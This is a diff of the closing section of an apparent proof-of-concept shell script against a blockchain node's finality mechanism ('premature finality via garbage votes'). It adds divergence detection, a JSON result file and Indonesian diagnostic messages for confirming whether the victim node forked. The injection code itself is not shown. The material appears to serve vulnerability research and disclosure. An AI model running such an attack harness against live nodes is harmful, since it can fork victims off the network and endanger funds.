+if [ "$DIV" = "1" ]; then
+  ARC=0
+  echo ">>> PREMATURE FINALITY VIA GARBAGE VOTES: victim divergen dari jaringan (max_delta=$MAXD, pertama=$DIV_AT) <<<"
+fi
+echo "{\"baseline\":{\"victim\":$BF_V,\"control\":$BF_C},\"outage\":{\"max_delta\":$MAXD,\"divergence_first\":\"$DIV_AT\"},\"post_recovery\":{\"victim\":$PF_V,\"control\":$PF_C},\"attacker_hits_last\":${HITS:-0}}" \
+  | tee "$OUT/outage-result.json"
 
 # ---------------------------------------------------------------- [9/9] AFTER + summary
 echo "[9/9] AFTER snapshot:"
-rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$VICTIM_RPC" | tee "$OUT/after-finalized.jsonl"; echo
+rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$VICTIM_RPC" | tee -a "$OUT/after-finalized.jsonl"; echo
 if [ -n "$VICTIM_PID" ]; then
   cp "$OUT/victim.log" "$OUT/victim-final.log"
 else
@@ -899,18 +1245,20 @@ else
 fi
 
 echo "===================================================================="
-if [ "${ARC:-3}" = "0" ]; then
-  echo "HASIL: PREMATURE FINALITY TERFORGE (exit=0)."
-  echo "Bukti  : $OUT/attack-transcript.log — FASE 3 'PREMATURE FINALITY FORGED' + FASE 5 retransmisi."
-elif [ "${ARC:-3}" = "3" ]; then
-  echo "HASIL: forge tidak teramati (exit=3). Diagnosa urut:"
-  echo "  1) $OUT/checkpoint1.json — jika FAIL: window finality tidak pernah terbuka (setup)."
-  echo "  2) grep 'insert first vote into local pool' $OUT/victim-final.log — jika kosong: vote tidak mencapai put_vote (session/enode)."
-  echo "  3) grep 'Succeed to update fork choice' $OUT/victim-final.log — jalur import-path aktif?"
+if [ "$ARC" = "0" ]; then
+  echo "HASIL: PREMATURE FINALITY TERFORGE + DIVERGENSI vs JARINGAN (exit=0)."
+  echo "Bukti  : $OUT/outage-timeline.log  — delta>0 selama outage (victim vs geth kontrol)"
+  echo "         $OUT/attack-transcript.log — injeksi per head + sync-dump attacker_hits=${HITS:-0}"
+  echo "         $OUT/outage-result.json"
 else
-  echo "HASIL: attacker exit=${ARC:-3} (anomali) — baca $OUT/attack-transcript.log"
+  echo "HASIL: divergensi tidak teramati (exit=3). Diagnosa urut:"
+  echo "  1) tail $TL: head_v MENTOK sementara head_c maju -> victim menolak blok wiggle solo;"
+  echo "     konfirmasi: grep -c 'backoff period' $OUT/victim-final.log"
+  echo "  2) fin_v == fin_c sejak awal -> jendela gate (justified==head-1) tak terbuka;"
+  echo "     cek attestation blok solo: eth_getBlockByNumber head_c via $CRPC (panjang extraData)"
+  echo "  3) attacker_hits=0 -> sesi bsc/2 tak aktif (grep ESTABLISHED $ALOG)"
 fi
 echo "Artefak : $OUT/"
 echo "Teardown: ./poc.sh clean"
 echo "===================================================================="
-exit "${ARC:-3}"
+exit "$ARC"
